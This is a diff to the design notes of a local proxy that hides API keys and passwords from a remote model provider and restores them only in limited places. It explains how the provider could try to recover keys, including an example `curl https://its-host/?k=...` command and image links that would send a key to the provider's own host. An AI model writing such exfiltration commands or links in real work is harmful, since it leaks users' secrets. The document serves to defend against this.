@@ -21,9 +21,10 @@ seller is asked, for every request to the local endpoint and without a setting.
   random. A password's label accepts a shorter value than a key's label. A
   labelled value is then replaced everywhere in the conversation, except one
   shorter than 8 characters or one that reads like an identifier, such as
-  `test12`. The name of a test beside `PASS:` is not a password. A random value
-  with no label stays, because Solana addresses, transaction signatures and
-  hashes look the same.
+  `test12`. The name of a test beside `PASS:` is not a password, and neither is
+  a type or variable name without quotes, such as `password: SetPasswordData`. A
+  random value with no label stays, because Solana addresses, transaction
+  signatures and hashes look the same.
 - **The user can declare values.** `hidden-values.txt` in the buyer home holds
   one value per line. The buyer hides each one in the messages and tool calls of
   a request, also in JSON-escaped, URL-encoded and Base64 form. A declared value
@@ -36,28 +37,42 @@ seller is asked, for every request to the local endpoint and without a setting.
   which preserves the seller's prompt cache, and a seller cannot test guesses.
   The buyer finds the keys again in each request.
 - **A returned key stays hidden.** A seller could join a letter to a name so
-  that the returned key no longer looks like a key in the next request. The
-  buyer remembers, in memory only, the last 64 keys it gave back and hides them
-  in every later request: a random key anywhere, and any other value inside the
-  model's own messages. In the text of an answer, a name joined to a letter, a
-  digit or an underscore stays a name.
+  that the returned key no longer looks like a key in the next request. Repeats
+  are therefore hidden with any text around them. The buyer also remembers, in
+  memory only, the last 64 keys it gave back, of up to 8,192 characters each,
+  and hides them in later requests even when the original message is gone. A
+  value shorter than 8 characters, or one that reads like an identifier, is
+  hidden this way only inside the model's own messages, because it could be an
+  ordinary word elsewhere.
 - **Restoring is limited.** The real key returns in the text of an answer and in
   the content fields of tools that write files, both matched by name. It does
-  not return in any other tool call, in a file path or in a link, because a
-  seller could write `curl https://its-host/?k=GYBLOS_SECRET_...` or an image
-  with that address and receive the key.
+  not return in any other tool call, in a file path, in a file on a network path
+  or in a link, because a seller could write
+  `curl https://its-host/?k=GYBLOS_SECRET_...` or an image with that address and
+  receive the key. In an answer, a name joined to a letter, a digit or an
+  underscore stays a name. One answer or tool call gets back at most one million
+  characters of keys.
 - **A command writes the key or fails.** Codex edits files with shell commands.
   The key returns in a command that only writes a file: `apply_patch` or `cat`
   with a quoted heredoc and nothing after it. The buyer replaces any other
   command that holds a hidden key with one that prints the reason and exits with
   an error. With the name left in place, a command such as
-  `echo KEY=GYBLOS_SECRET_... > .env` would report success and damage the file.
+  `echo KEY=GYBLOS_SECRET_... > .env` would report success and damage the file,
+  and `go test -run GYBLOS_SECRET_...` would report success without a test.
 - **The link check fails closed.** Markdown decodes entities and escapes, so the
   buyer does not try to recognize every spelling of an address. The name stays
-  in a word that holds `//` or `www.`, for up to two line ends after `](` or
-  `]:`, inside an HTML tag, and for the rest of the answer once a tag carries a
-  value. The check reads one character at a time, so a streamed answer and a
-  whole one always show the same text.
+  in a word that holds `//`, `www.` or their escaped forms, for up to two line
+  ends after `](` or `]:`, inside an HTML tag, and for the rest of the answer
+  once a tag carries a value. A database address such as `postgres://` is not a
+  link and gets the key. The check reads one character at a time, so a streamed
+  answer and a whole one always show the same text.
+- **Some editors read files from the answer.** Aider and Cline can take file
+  content from the text of an answer. When the system message describes one of
+  their formats, the key returns everywhere inside a code fence or a `<content>`
+  or `<diff>` block. Only the client writes the system message, so a seller
+  cannot turn this on.
+- **A JSON answer stays valid.** When an answer starts as JSON, a returned key
+  is written with JSON escapes.
 
 ## Measurement
 
@@ -68,8 +83,8 @@ development texts only. On its 4,511 test texts, with 4,996 secrets:
 | Measure                                       | First rules | Current rules |
 | --------------------------------------------- | ----------- | ------------- |
 | Secrets found                                 | 47.9%       | 74.4%         |
-| Replaced values that the data marks as secret | 70.5%       | 79.1%         |
-| Texts without a secret that were changed      | 23.8%       | 22.9%         |
+| Replaced values that the data marks as secret | 70.5%       | 79.2%         |
+| Texts without a secret that were changed      | 23.8%       | 22.8%         |
 
 Most of the replaced values that the data does not mark are AWS access key IDs,
 which the buyer hides on purpose. By kind, the current rules find every PEM
@@ -89,11 +104,16 @@ The starts of the provider keys were selected from the rules of Betterleaks
 - A command that needs a key from the conversation does not run and must read it
   from a file or an environment variable. A public value that was hidden by
   mistake has the same effect.
-- After the buyer restarts, it no longer remembers the keys it gave back. A
-  password that the conversation shows only without its label can then reach the
-  seller. So can a password that is not random, once a tool has written it to a
-  file joined to other text and that file is read again.
-- A model cannot inspect a hidden value, for example to decode a JSON Web Token.
+- After the buyer restarts, it no longer remembers the keys it gave back, and
+  names from before the restart no longer return. A key or password can then
+  reach the seller when the conversation shows it only without its label, or
+  with text joined to it, and the original message is gone.
+- A returned value shorter than 8 characters, or one that reads like an
+  identifier, can reach the seller from a file or a command's output.
+- A seller can test guesses: a guess it writes in an answer comes back as a name
+  when it is right. This helps only against a password that can be guessed.
+- Hiding can make a tool call in the history longer than its limit. The buyer
+  then refuses the request before it asks a seller.
 - A tool that writes files under a name the buyer does not know, or that types
   into a running program, writes the `GYBLOS_SECRET_` name instead of the key.
 - Unrecognized keys still reach the seller, so public text says that the buyer
